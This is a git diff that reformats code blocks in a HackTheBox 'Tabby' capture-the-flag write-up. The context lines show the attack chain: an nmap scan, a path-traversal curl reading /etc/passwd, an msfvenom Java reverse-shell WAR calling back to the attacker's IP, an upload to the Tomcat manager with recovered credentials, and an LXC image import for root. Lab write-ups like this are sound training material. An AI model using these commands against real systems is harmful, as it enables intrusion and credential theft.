@@ -18,10 +18,10 @@ This is my first attempt at making a writeup for a HackTheBox machine. It contai
 ### Recon
 We begin this by running a port scan with nmap (actually zenmap).
 ```bash
-
-nmap -p- -T4 -A -v 10.10.10.194
 # This is also the command used by using "Intense scan, all TCP ports" in zenmap
+nmap -p- -T4 -A -v 10.10.10.194
 ```
+
 <img src="/assets/img/HTB/tabby/port_scan.png" alt="Port Scan" class="center-image" />
 We can see that this machine is exposing 3 services: ssh on port 22, an Apache web server on port 80 and a tomcat server on port 8080.
 
@@ -39,7 +39,6 @@ By taking a look at the code, we see an URL that has a 'file' URL parameter.
 This hints at a possible Local-File Inclusion (LFI) vulnerability.  
 We test this with some files that belong to the web app (ex: index.html) and then try accessing /etc/passwd (we already know this is running on Linux).
 ```bash
-
 curl http://10.10.10.194/news.php\?file\=statement\?news.php\?file\=../../../../../../../../etc/passwd
 ```
 <img src="/assets/img/HTB/tabby/etc_passwd.png" alt="/etc/passwd contents" class="center-image" />
@@ -67,7 +66,6 @@ First, we'll create a payload (a reverse shell) using msfvenom. Then, we'll uplo
 And after that we'll open a listener using nc and go to the URL corresponding to our payload in a browser in order to run it.  
 
 ```bash
-
 msfvenom -p java/shell_reverse_tcp lhost=10.10.14.62 lport=1337 -f war -o n00b.war
 export pass=\$3cureP4s5w0rd123!
 curl -v -u tomcat:$pass --upload-file n00b.war "http://10.10.10.194:8080/manager/text/deploy?path=/n00b&update=true"
@@ -121,7 +119,6 @@ Then, we use netcat to transfer the generated binary to our target machine.
 On the target machine, we import the image and create a new container based on that image.  
 
 ```bash
-
 # Importing image
 lxc image import ./alpine-v3.12-x86_64-20201121_1111 --alias test01
 
